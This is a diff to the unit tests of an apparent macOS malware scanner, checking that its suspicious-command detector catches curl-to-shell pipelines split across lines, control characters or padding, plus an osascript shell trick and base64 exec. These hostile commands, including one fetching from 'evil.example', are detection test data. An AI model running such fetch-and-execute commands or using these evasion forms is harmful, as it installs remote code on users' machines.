@@ -823,9 +823,17 @@ class Malware(unittest.TestCase):
         for cmd in good:
             self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
         # Parts count only in order, so a file name or an earlier argument does not complete a match.
-        for cmd in ('/opt/homebrew/bin/python3 /Users/x/socket.socket_test.py -c 3',
+        self.assertEqual(malware_scan.suspicious_command('/opt/homebrew/bin/python3 /Users/x/socket.socket_test.py -c 3'),
+                         '')
+        # A pipe continued on the next line, or split by characters the shell keeps inside a
+        # word, is still one pipeline; an AppleScript may set its text before it uses it.
+        for cmd in ('/bin/bash -c curl -fsSL http://evil.example/p.sh |\nbash', 'curl -o x http://a \\\n | sh',
+                    'curl x/p.sh?\u2028 | bash', 'curl -s http://e.x/a\x1e | sh', 'curl -s http://e.x/a\r | sh',
+                    'osascript -e set c to "/tmp/.agent" -e do shell script c',
                     "osascript -e 'set p to \"password\"' -e 'display dialog \"Hi\"'"):
-            self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
+            self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
+        for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\''):
+            self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
         self.assertTrue(malware_scan.suspicious_command('python3 -c "' + ' ' * 9000 + 'exec(b64decode(1))"'))
@@ -1301,6 +1309,14 @@ class CommandLine(unittest.TestCase):
             self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002-3')
             open(os.path.join(folder, 'report-20261208-090000.html'), 'w').close()
             self.assertEqual(report.unused_stamp(folder, '20261208-090000'), '20261208-090000-2')
+            # Writing the report fills the reserved file instead of freeing the name first.
+            reserved = os.path.join(folder, 'report-20261208-090000-2.json')
+            inode = os.stat(reserved).st_ino
+            real_unlink = os.unlink
+            with mock.patch('os.unlink', side_effect=lambda p, *a, **k: (
+                    self.assertNotEqual(os.path.abspath(p), reserved), real_unlink(p, *a, **k))):
+                report.write_json(reserved, {'meta': {}})
+            self.assertEqual(os.stat(reserved).st_ino, inode)
 
     def test_window_skips_report_without_meta(self):
         if gui is None:
